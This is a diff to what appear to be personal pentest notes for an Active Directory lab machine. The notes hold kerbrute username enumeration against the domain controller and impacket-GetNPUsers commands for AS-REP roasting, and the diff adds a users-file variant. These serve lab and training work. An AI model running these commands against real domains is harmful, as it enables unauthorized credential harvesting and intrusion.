@@ -13,6 +13,7 @@ Find out usernames and credentials. Also check for known vulnerabilities to be e
 
 [impacket SecureAuth](https://www.secureauth.com/labs/open-source-tools/impacket/)
 
+
 # Walkthrough
 
 ## Enumerate users
@@ -30,5 +31,7 @@ if clock skew too great → ntpdate 10.10.10.179
 
 `/home/kali/go/bin/kerbrute userenum -d domain.com /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt --dc 10.10.10.179`
 
-`for user in $(cat users); do impacket-GetNPUsers -no-pass -dc-ip 10.10.10.179 domain.com/${user} | grep -v Impacket; done`
+`for user in $(cat users.txt); do impacket-GetNPUsers -no-pass -dc-ip 10.10.10.179 domain.com/${user} | grep -v Impacket; done`
+
+`impacket-GetNPUsers domain.com/ -no-pass -usersfile users.txt -dc-ip 10.10.10.179 | grep -v 'KDC_ERR_C_PRINCIPAL_UNKNOWN'`
 
